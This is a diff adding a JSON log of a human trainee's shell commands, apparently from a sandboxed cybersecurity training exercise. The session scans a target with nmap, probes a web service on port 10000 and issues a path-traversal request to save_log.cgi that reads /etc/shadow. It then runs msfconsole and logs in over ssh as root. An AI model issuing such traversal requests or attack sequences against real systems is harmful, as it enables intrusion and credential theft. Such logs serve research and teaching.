@@ -1,0 +1,353 @@
+{
+ "session_id": "svabensky-Locust_3302_2021-04-22_sandbox-24-0",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1619100937.96,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "clear",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "ls",
+   "t_start": 1.4229998588562012,
+   "t_enter": 1.4229998588562012,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "pwd",
+   "t_start": 5.94599986076355,
+   "t_enter": 5.94599986076355,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "ping 172.18.1.5",
+   "t_start": 36.07800006866455,
+   "t_enter": 36.07800006866455,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "ping --help",
+   "t_start": 109.59500002861023,
+   "t_enter": 109.59500002861023,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "ping -a",
+   "t_start": 116.44000005722046,
+   "t_enter": 116.44000005722046,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 6,
+   "text": "ping -a 192.168.0.1",
+   "t_start": 130.15700006484985,
+   "t_enter": 130.15700006484985,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 7,
+   "text": "curl 172.18.1.5",
+   "t_start": 174.1119999885559,
+   "t_enter": 174.1119999885559,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 8,
+   "text": "ping",
+   "t_start": 196.54999995231628,
+   "t_enter": 196.54999995231628,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 9,
+   "text": "ping 172.18.1.5",
+   "t_start": 227.09699988365173,
+   "t_enter": 227.09699988365173,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 10,
+   "text": "arp -a",
+   "t_start": 327.00999999046326,
+   "t_enter": 327.00999999046326,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 11,
+   "text": "arp -a",
+   "t_start": 342.1050000190735,
+   "t_enter": 342.1050000190735,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 12,
+   "text": "vague",
+   "t_start": 362.38100004196167,
+   "t_enter": 362.38100004196167,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 13,
+   "text": "telnet 172.18.1.5",
+   "t_start": 388.82299995422363,
+   "t_enter": 388.82299995422363,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 14,
+   "text": "nmap --help",
+   "t_start": 419.0529999732971,
+   "t_enter": 419.0529999732971,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 15,
+   "text": "nmap 172.18.1.5",
+   "t_start": 431.12599992752075,
+   "t_enter": 431.12599992752075,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 16,
+   "text": "ssh",
+   "t_start": 454.97899985313416,
+   "t_enter": 454.97899985313416,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 17,
+   "text": "ssh 172.18.1.5",
+   "t_start": 466.1889998912811,
+   "t_enter": 466.1889998912811,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 18,
+   "text": "nmap --help | grep \"sV\n\"",
+   "t_start": 607.4649999141693,
+   "t_enter": 607.4649999141693,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 19,
+   "text": "nmap --help | grep \"sV\"",
+   "t_start": 612.2479999065399,
+   "t_enter": 612.2479999065399,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 20,
+   "text": "nmap -sV 172.18.1.5",
+   "t_start": 623.162999868393,
+   "t_enter": 623.162999868393,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 21,
+   "text": "curl 172.18.1.5:10000",
+   "t_start": 750.6259999275208,
+   "t_enter": 750.6259999275208,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 22,
+   "text": "curl 172.18.1.5:10000 > tmp.html",
+   "t_start": 760.0429999828339,
+   "t_enter": 760.0429999828339,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 23,
+   "text": "less tmp.html",
+   "t_start": 762.829999923706,
+   "t_enter": 762.829999923706,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 24,
+   "text": "curl 172.18.1.5:10000/updown/upload.cgi",
+   "t_start": 974.2649998664856,
+   "t_enter": 974.2649998664856,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 25,
+   "text": "apt install lynx",
+   "t_start": 1038.3269999027252,
+   "t_enter": 1038.3269999027252,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 26,
+   "text": "curl 172.18.1.5:10000/syslog/save_log.cgi?view=1&file=/etc/shadow",
+   "t_start": 1071.8899998664856,
+   "t_enter": 1071.8899998664856,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 27,
+   "text": "curl 172.18.1.5:10000/syslog/save_log.cgi?view=1&file=/etc/",
+   "t_start": 1106.5479998588562,
+   "t_enter": 1106.5479998588562,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 28,
+   "text": "ls /etc/shadow",
+   "t_start": 1118.832999944687,
+   "t_enter": 1118.832999944687,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 29,
+   "text": "cat /etc/shadow",
+   "t_start": 1122.4800000190735,
+   "t_enter": 1122.4800000190735,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 30,
+   "text": "curl 172.18.1.5:10000/syslog/save_log.cgi?view=1&file=/etc/shadow",
+   "t_start": 1128.2730000019073,
+   "t_enter": 1128.2730000019073,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 31,
+   "text": "msfconsole",
+   "t_start": 1219.856999874115,
+   "t_enter": 1219.856999874115,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 32,
+   "text": "vim tmp.sh",
+   "t_start": 1390.348000049591,
+   "t_enter": 1390.348000049591,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 33,
+   "text": "chmod +x tmp.sh",
+   "t_start": 1401.3529999256134,
+   "t_enter": 1401.3529999256134,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 34,
+   "text": "./tmp.sh 172.18.1.5",
+   "t_start": 1431.9459998607635,
+   "t_enter": 1431.9459998607635,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 35,
+   "text": "ssh root@172.18.1.5",
+   "t_start": 1463.9319999217987,
+   "t_enter": 1463.9319999217987,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 36,
+   "text": "msfconsole",
+   "t_start": 1545.0999999046326,
+   "t_enter": 1545.0999999046326,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 37,
+   "text": "msfconsole",
+   "t_start": 1674.2219998836517,
+   "t_enter": 1674.2219998836517,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "human"
+}
